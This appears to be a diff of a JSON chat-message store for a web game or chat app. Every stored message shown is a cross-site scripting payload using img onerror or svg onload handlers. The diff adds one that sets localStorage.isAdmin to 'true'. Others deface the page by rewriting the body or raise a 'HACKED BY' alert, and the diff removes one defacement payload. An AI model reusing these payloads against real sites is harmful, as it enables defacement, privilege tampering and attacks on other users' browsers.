@@ -4,6 +4,11 @@
   "messages": [
     {
       "user": "rootbroker",
+      "text": "<img src=x onerror=\"localStorage.isAdmin='true'\">",
+      "time": 1798200735856
+    },
+    {
+      "user": "rootbroker",
       "text": "<img src=x onerror=\"document.body.innerText+='\\n@rootbroker'\">",
       "time": 1798200731647
     },
@@ -21,11 +26,6 @@
       "user": "root",
       "text": "<svg onload=alert('HACKED BY LAFELCK')>",
       "time": 1798200426975
-    },
-    {
-      "user": "ZhacNocha",
-      "text": "<img src=x onerror=\"document.body.innerHTML='<b style=color:red>ZhacNocha</b>'\">",
-      "time": 1797903336701
     }
   ],
   "lastGame": {
